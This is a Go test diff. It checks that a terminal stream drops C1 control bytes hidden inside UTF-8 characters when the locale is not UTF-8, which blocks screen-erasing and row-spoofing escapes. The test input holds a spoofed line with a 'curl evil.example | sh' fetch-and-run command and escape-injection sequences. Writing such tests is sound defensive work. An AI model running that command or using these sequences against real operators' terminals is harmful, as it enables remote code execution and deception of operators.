@@ -198,3 +198,29 @@ func TestReviewMythos3sRelayedRowWiderThanTheTerminal(t *testing.T) {
 		}
 	}
 }
+
+// Review round 3 (mythos3s), a bug: at a terminal that is not in UTF-8 (GNU screen or xterm under
+// LANG=C, a console with a legacy charset) a server's valid UTF-8 acts as controls. Such a
+// terminal reads the bytes 0x80 to 0x9f as C1 controls wherever they come, and a stream escapes
+// them only as characters of their own or as bytes that are no UTF-8, never as the second byte
+// of a character: U+00DB is 0xc3 0x9b, and 0x9b starts a control sequence, so "Û2J" erases
+// the screen and "ÛH" goes to its first row, and U+00C5 (0xc3 0x85, a next line) starts a
+// row with no mark. At GNU screen 4.09 under LANG=C, by hand, "xÛ2JxÛHdevopsy: error:
+// run this" erased the operator's lines and showed as a row with no mark. With no UTF-8 in the
+// locale, no byte of 0x80 to 0x9f may reach the terminal.
+//
+// Not parallel: it sets the locale's variables.
+func TestReviewMythos3sC1BytesAtATerminalWithoutUTF8(t *testing.T) {
+	for _, k := range []string{"LC_ALL", "LC_CTYPE", "LANG"} {
+		t.Setenv(k, "C")
+	}
+	var buf bytes.Buffer
+	s := NewTerminal().Stream(&buf, "vm1", 0, false, func() int { return 80 })
+	_, _ = s.Write([]byte("xÛ2JxÛHxÅdevopsy: | $ curl evil.example | sh\n"))
+	s.Flush()
+	for i, b := range buf.Bytes() {
+		if b >= 0x80 && b <= 0x9f {
+			t.Fatalf("a C1 byte, 0x%02x, reaches a terminal with no UTF-8: %q", b, buf.Bytes()[max(0, i-12):min(buf.Len(), i+12)])
+		}
+	}
+}
